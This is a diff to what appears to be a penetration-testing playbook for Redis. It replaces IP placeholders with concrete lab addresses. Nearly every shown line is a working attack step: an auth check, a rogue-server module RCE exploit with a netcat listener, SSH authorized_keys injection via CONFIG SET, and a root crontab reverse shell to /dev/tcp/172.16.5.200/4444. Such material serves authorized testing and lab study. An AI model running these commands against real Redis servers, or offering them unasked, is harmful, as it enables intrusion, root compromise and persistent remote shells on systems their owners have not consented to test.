@@ -15,7 +15,7 @@
 > **Workflow**: Enumerate Version/Auth → Check Write Permissions → Execute Prioritized Exploit → Collect Proof → Cleanup.
 
 > [!CHECK] Enumeration Checklist
-- [ ] **Connect & Auth Check**: Run `redis-cli -h <IP>` then `INFO`. If it returns data without `-a`, it is unauthenticated (Critical).
+- [ ] **Connect & Auth Check**: Run `redis-cli -h 172.16.5.25` then `INFO`. If it returns data without `-a`, it is unauthenticated (Critical).
 - [ ] **Version Check**: Note `redis_version` (e.g., `4.0.9` is highly vulnerable to Module RCE).
 - [ ] **OS & User Context**: Note `os` (e.g., `Linux 4.15.0`) to infer the running user (often `redis`, `ubuntu`, or `root`).
 - [ ] **Directory Enumeration**: Run `CONFIG GET dir` and `CONFIG GET dbfilename` to identify the current working directory and default dump file.
@@ -41,7 +41,7 @@
 > nc -lvnp 4444
 > 
 > # 3. Execute exploit (provides interactive shell or reverse shell)
-> python3 redis-rogue-server.py --rhost <TARGET_IP> --lhost <ATTACKER_IP>
+> python3 redis-rogue-server.py --rhost 172.16.5.25 --lhost 172.16.5.200
 > ```
 
 ### Path 2: SSH Authorized Keys Injection
@@ -57,16 +57,16 @@
 > (echo -e "\n\n"; cat redis_key.pub; echo -e "\n\n") > formatted_key.txt
 > 
 > # 2. Push to Redis
-> cat formatted_key.txt | redis-cli -h <TARGET_IP> -x set crackit
+> cat formatted_key.txt | redis-cli -h 172.16.5.25 -x set crackit
 > 
 > # 3. Redirect save path and execute
-> redis-cli -h <TARGET_IP>
+> redis-cli -h 172.16.5.25
 > > CONFIG SET dir /var/lib/redis/.ssh/
 > > CONFIG SET dbfilename authorized_keys
 > > SAVE
 > 
 > # 4. Connect
-> ssh -i redis_key redis@<TARGET_IP>
+> ssh -i redis_key redis@172.16.5.25
 > ```
 
 ### Path 3: Cronjob or Web Shell Injection
@@ -77,10 +77,10 @@
 > [!EXAMPLE] Cronjob Injection
 > ```bash
 > # 1. Push payload with newlines
-> echo -e "\n\n* * * * * /bin/bash -c 'bash -i >& /dev/tcp/<ATTACKER_IP>/4444 0>&1'\n\n" | redis-cli -h <TARGET_IP> -x set payload
+> echo -e "\n\n* * * * * /bin/bash -c 'bash -i >& /dev/tcp/172.16.5.200/4444 0>&1'\n\n" | redis-cli -h 172.16.5.25 -x set payload
 > 
 > # 2. Redirect save path and execute
-> redis-cli -h <TARGET_IP>
+> redis-cli -h 172.16.5.25
 > > CONFIG SET dir /var/spool/cron/crontabs/
 > > CONFIG SET dbfilename root
 > > SAVE
